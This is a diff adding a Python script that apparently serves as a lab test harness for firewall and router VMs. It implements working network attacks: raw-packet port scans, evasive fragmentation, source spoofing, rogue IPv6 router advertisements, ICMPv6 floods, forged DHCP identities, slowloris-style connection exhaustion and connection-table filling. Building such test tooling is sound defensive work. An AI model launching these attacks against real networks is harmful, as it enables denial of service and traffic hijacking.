@@ -1,0 +1,169 @@
+#!/usr/bin/env python3
+"""Attacks from inside one of the lab's namespaces. Only for the VMs of these tests.
+Usage: ip netns exec NAMESPACE attack WHAT ARGS... Every attack prints one line."""
+import collections, os, random, re, select, socket, ssl, struct, sys, time
+
+what, args = sys.argv[1], sys.argv[2:]
+
+
+def checksum(b):
+    if len(b) % 2: b += b"\0"
+    s = sum(struct.unpack(f"!{len(b) // 2}H", b))
+    while s >> 16: s = (s & 0xffff) + (s >> 16)
+    return ~s & 0xffff
+
+
+def six(a): return ":" in a
+def raw(a): return socket.inet_pton(socket.AF_INET6 if six(a) else socket.AF_INET, a)
+
+
+def pseudo(src, dst, proto, n):
+    return raw(src) + raw(dst) + (struct.pack("!IHBB", n, 0, 0, proto) if six(src) else struct.pack("!BBH", 0, proto, n))
+
+
+def ip(src, dst, proto, data, frag=0, ident=0, ttl=64):
+    if six(src): return struct.pack("!IHBB", 0x60000000, len(data), proto, ttl) + raw(src) + raw(dst) + data
+    h = struct.pack("!BBHHHBBH", 0x45, 0, 20 + len(data), ident, frag, ttl, proto, 0) + raw(src) + raw(dst)
+    return h[:10] + struct.pack("!H", checksum(h)) + h[12:] + data
+
+
+def tcp(src, dst, sport, dport, flags=2):
+    h = struct.pack("!HHIIBBHHH", sport, dport, random.getrandbits(32), 0, 0x50, flags, 64240, 0, 0)
+    return h[:16] + struct.pack("!H", checksum(pseudo(src, dst, 6, len(h)) + h)) + h[18:]
+
+
+def udp(src, dst, sport, dport, data=b"\0" * 12):
+    h = struct.pack("!HHHH", sport, dport, 8 + len(data), 0) + data
+    return h[:6] + struct.pack("!H", checksum(pseudo(src, dst, 17, len(h)) + h) or 0xffff) + h[8:]
+
+
+def icmp6(src, dst, kind, body):
+    h = struct.pack("!BBH", kind, 0, 0) + body
+    return h[:2] + struct.pack("!H", checksum(pseudo(src, dst, 58, len(h)) + h)) + h[4:]
+
+
+class Wire:
+    """Frames on one interface, to one Ethernet address."""
+    def __init__(self, dev, to):
+        self.s = socket.socket(socket.AF_PACKET, socket.SOCK_RAW, socket.htons(3)); self.s.bind((dev, 0))
+        self.s.setsockopt(socket.SOL_SOCKET, socket.SO_RCVBUF, 1 << 24)
+        self.me, self.to = self.s.getsockname()[4], bytes.fromhex(to.replace(":", ""))
+    def send(self, packet): self.s.send(self.to + self.me + (b"\x86\xdd" if packet[0] >> 4 == 6 else b"\x08\0") + packet)
+    def packets(self, seconds):
+        end = time.time() + seconds
+        while (left := end - time.time()) > 0:
+            if select.select([self.s], [], [], left)[0]:
+                f, who = self.s.recvfrom(65535)
+                if who[2] != 4: yield f[14:]   # not our own
+
+
+def answers(wire, src, dst, seconds=2):
+    """{"tcp 443 open", ...}: what dst sent back to src."""
+    out = set()
+    for p in wire.packets(seconds):
+        v6 = p[0] >> 4 == 6
+        if p[0] >> 4 not in (4, 6) or v6 != six(src): continue
+        a, b, proto, d = (p[8:24], p[24:40], p[6], p[40:]) if v6 else (p[12:16], p[16:20], p[9], p[(p[0] & 15) * 4:])
+        if a != raw(dst) or b != raw(src): continue
+        if proto == 6: out.add(f"tcp {struct.unpack('!H', d[:2])[0]} {'open' if d[13] & 18 == 18 else 'refused'}")
+        elif proto == 17: out.add(f"udp {struct.unpack('!H', d[:2])[0]}")
+        elif not (v6 and d[0] in (135, 136)): out.add(f"icmp {d[0]}/{d[1]}")
+    return out
+
+
+def show(found): print("answers:", ", ".join(sorted(found)) or "none")
+
+
+if what == "scan":       # DEV ROUTER-MAC FROM TO: every TCP port, then the UDP ports where something could listen
+    w = Wire(args[0], args[1]); src, dst = args[2:4]; found = set()
+    for first in range(1, 65536, 4096):
+        for port in range(first, min(first + 4096, 65536)): w.send(ip(src, dst, 6, tcp(src, dst, 40000 + port % 20000, port)))
+        found |= answers(w, src, dst, .4)
+    for flags in (0, 1, 16, 18, 41):   # NULL, FIN, ACK, SYN+ACK, Xmas
+        for port in (22, 53, 443, 8953): w.send(ip(src, dst, 6, tcp(src, dst, 39000 + flags, port, flags)))
+    for port in list(range(1, 1025)) + [1194, 1900, 3478, 4500, 5353, 5355, 8953, 9993, 41641, 51820]: w.send(ip(src, dst, 17, udp(src, dst, 38000, port)))
+    show(found | answers(w, src, dst))
+elif what == "fragments":  # DEV ROUTER-MAC FROM TO: requests cut into pieces of 8 bytes, in order, backwards, and overlapping
+    w = Wire(args[0], args[1]); src, dst = args[2:4]
+    for n, port in enumerate((22, 53, 443)):
+        for m, how in enumerate(("order", "backwards", "overlap")):
+            t = tcp(src, dst, 37000 + 10 * n + m, port); pieces = [(i, t[i:i + 8]) for i in range(0, len(t), 8)]
+            if how == "backwards": pieces.reverse()
+            if how == "overlap": pieces.insert(0, (0, tcp(src, dst, 37000 + 10 * n + m, 9)[:8]))
+            for off, data in pieces: w.send(ip(src, dst, 6, data, (off // 8) | (0x2000 if off + 8 < len(t) else 0), 100 + 10 * n + m))
+    show(answers(w, src, dst))
+elif what == "spoof":    # DEV ROUTER-MAC FROM TO PORT: one TCP and one UDP packet with a false sender
+    w = Wire(args[0], args[1]); src, dst, port = args[2], args[3], int(args[4])
+    for _ in range(3): w.send(ip(src, dst, 6, tcp(src, dst, 36000, port))); w.send(ip(src, dst, 17, udp(src, dst, 36000, port, b"spoofed-packet")))
+    print("sent")
+elif what == "listen":   # DEV SECONDS TEXT: does a packet with this text, or a SYN from port 36000, arrive?
+    w = Wire(args[0], "00:00:00:00:00:00"); n = 0
+    for p in w.packets(float(args[1])): n += args[2].encode() in p or (len(p) > 24 and p[9] == 6 and p[20:22] == struct.pack("!H", 36000))
+    print("arrived:", n)
+elif what == "advertise":  # DEV: "I am the router, use my prefix and my DNS", and a redirect
+    w = Wire(args[0], "33:33:00:00:00:01"); src = "fe80::bad"
+    body = struct.pack("!BBHII", 64, 0, 1800, 0, 0) + struct.pack("!BBBBIII", 3, 4, 64, 0xc0, 3600, 3600, 0) + raw("2001:db8:bad::") + b"\x01\x01" + w.me
+    for _ in range(5): w.send(ip(src, "ff02::1", 58, icmp6(src, "ff02::1", 134, body), ttl=255)); time.sleep(.2)
+    print("sent")
+elif what == "flood6":   # FROM TO SECONDS PER-SECOND: IPv6 pings, as from anywhere on the internet
+    s = socket.socket(socket.AF_INET6, socket.SOCK_RAW, 58); s.bind((args[0], 0)); s.setsockopt(socket.SOL_SOCKET, socket.SO_SNDBUF, 1 << 22)
+    n, start, end = 0, time.time(), time.time() + float(args[2])
+    while time.time() < end:
+        for _ in range(int((time.time() - start) * int(args[3])) - n):
+            try: s.sendto(icmp6(args[0], args[1], 128, struct.pack("!HH", n & 0xffff, 1)), (args[1], 0))
+            except OSError: pass
+            n += 1
+        time.sleep(.002)
+    print("sent", n)
+elif what == "dhcp":     # DEV NAME-IN-HEX MAC [CLASS-IN-HEX]: get an address as a device with this name
+    dev, name, mac = args[0], bytes.fromhex(args[1]), bytes.fromhex(args[2].replace(":", ""))
+    s = socket.socket(socket.AF_PACKET, socket.SOCK_RAW, socket.htons(0x800)); s.bind((dev, 0)); xid = os.urandom(4)
+    def ask(kind, more=b""):
+        o = b"\x63\x82\x53\x63" + bytes([53, 1, kind]) + bytes([12, len(name)]) + name + bytes([81, len(name) + 3, 0, 0, 0]) + name + bytes([60, len(name)]) + name + more + b"\xff"
+        d = struct.pack("!BBBB4sHH", 1, 1, 6, 0, xid, 0, 0x8000) + bytes(16) + mac + bytes(10 + 192) + o
+        s.send(b"\xff" * 6 + mac + b"\x08\0" + ip("0.0.0.0", "255.255.255.255", 17, udp("0.0.0.0", "255.255.255.255", 68, 67, d))); end = time.time() + 5
+        while time.time() < end:
+            if select.select([s], [], [], .5)[0]:
+                p = s.recv(2000)[14:]
+                if p[9] == 17 and p[28 + 4:28 + 8] == xid and p[28] == 2: return p[28 + 16:28 + 20], p[28 + 240:]
+        return None, b""
+    a, o = ask(1)
+    if a: server = o[o.index(b"\x36\x04") + 2:][:4]; a, o = ask(3, b"\x32\x04" + a + b"\x36\x04" + server)
+    print("address", socket.inet_ntoa(a) if a else "none")
+elif what == "slow":     # HOST CONNECTIONS SECONDS HOW: open many connections and be slow: "tls" (say nothing), "head" or "body"
+    host, count, seconds, how = args[0], int(args[1]), float(args[2]), args[3]
+    ctx = ssl.create_default_context(); ctx.check_hostname = False; ctx.verify_mode = ssl.CERT_NONE; open_, end = [], time.time() + seconds
+    import concurrent.futures, resource; resource.setrlimit(resource.RLIMIT_NOFILE, (count + 100, count + 100))
+    def one(i):
+        try:
+            c = socket.create_connection((host, 443), 5)
+            if how != "tls": c = ctx.wrap_socket(c)
+            if how == "head": c.sendall(b"GET /api/status HTTP/1.1\r\nHost: x\r\nX: ")
+            if how == "body": c.sendall(b"POST /api/login HTTP/1.1\r\nHost: x\r\nContent-Type: application/json\r\nContent-Length: 1048000\r\n\r\n" + b'{"user":"' + b"a" * 1047000)
+            return c
+        except OSError: return None
+    with concurrent.futures.ThreadPoolExecutor(64) as x: open_ = [c for c in x.map(one, range(count)) if c]
+    print("connections", len(open_), flush=True); time.sleep(max(0, end - time.time())); alive = 0
+    for c in open_:
+        c.setblocking(False)
+        try: alive += c.recv(1) != b""
+        except (BlockingIOError, ssl.SSLWantReadError): alive += 1
+        except OSError: pass
+    print("still open", alive)
+elif what == "fill":     # TO COUNT ROUNDS: as many connections as possible, each with an answer, to use up the connection table
+    s = [socket.socket(socket.AF_INET, socket.SOCK_DGRAM) for _ in range(8)]; n = int(args[1])
+    for x in s: x.bind(("", 0)); x.setblocking(False)
+    base = args[0].rsplit(".", 1)[0]
+    for _ in range(int(args[2])):   # the kernel protects those that go on for more than two seconds
+        for i in range(n):
+            s[i % 8].sendto(b"x", (f"{base}.{1 + i % 250}", 1024 + (i // 8) % 60000))
+            if i % 100 == 0: time.sleep(.004)
+    print("sent", n)
+elif what == "echo":     # answers every UDP packet, on every address
+    s = socket.socket(socket.AF_INET, socket.SOCK_RAW, 17); s.setsockopt(socket.SOL_SOCKET, socket.SO_RCVBUF, 1 << 25)
+    while True:
+        p, who = s.recvfrom(100); a, b = struct.unpack("!HH", p[20:24]); src, dst = socket.inet_ntoa(p[12:16]), socket.inet_ntoa(p[16:20])
+        if b < 1024 or p[28:29] != b"x": continue
+        out = socket.socket(socket.AF_INET, socket.SOCK_RAW, socket.IPPROTO_RAW) if "out" not in globals() else out
+        out.sendto(ip(dst, src, 17, udp(dst, src, b, a, b"x")), (src, 0))
+else: sys.exit(f"{what}?")
